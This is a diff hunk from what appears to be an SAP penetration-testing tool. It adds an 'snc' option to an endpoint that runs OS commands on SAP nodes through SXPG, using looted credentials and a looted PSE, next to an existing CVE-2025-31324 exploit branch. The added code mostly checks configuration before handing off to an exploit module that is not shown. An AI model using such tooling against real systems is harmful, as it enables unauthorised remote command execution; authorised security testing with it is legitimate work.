@@ -16628,6 +16628,32 @@ def create_app(api: SAPMAPApi) -> Bottle:
             result = sapmap_exploit.execute_os_command(
                 node, command, params, creds=creds,
                 wsrfc_route=wsrfc_route, prefer="wsrfc")
+        elif method == "snc":
+            # Issue #305 PR 5b: force SXPG over the classic SNC+CPIC
+            # transport even when the node also has a scanner-detected
+            # wsRFC endpoint.  For operators with a looted PSE who want
+            # SNC's trust boundary and not wsRFC's WSS one.
+            creds = node.best_credentials()
+            if not creds:
+                return json.dumps({"error": "No credentials available"})
+            # Precondition enumeration mirrors _get_connection's warn
+            # branch so operators see exactly what's missing rather than
+            # a cryptic "SNC params NOT added" diagnostic buried in logs.
+            _snc_posture_missing = []
+            if not getattr(api.state, "snc_secudir", ""):
+                _snc_posture_missing.append("state.snc_secudir")
+            if not getattr(api.state, "snc_sapcryptolib", ""):
+                _snc_posture_missing.append("state.snc_sapcryptolib")
+            if not getattr(api.state, "snc_identity", ""):
+                _snc_posture_missing.append("state.snc_identity")
+            if not (getattr(node, "snc_partnername", "") or "").strip():
+                _snc_posture_missing.append("node.snc_partnername")
+            if _snc_posture_missing:
+                return json.dumps({"error":
+                    "method='snc' requires full SNC posture configured: "
+                    "missing " + ", ".join(_snc_posture_missing)})
+            result = sapmap_exploit.execute_os_command(
+                node, command, params, creds=creds, prefer="snc")
         elif method == "cve_31324":
             if not node.cve_2025_31324_vulnerable:
                 return json.dumps({"error": "CVE-2025-31324 not confirmed — "
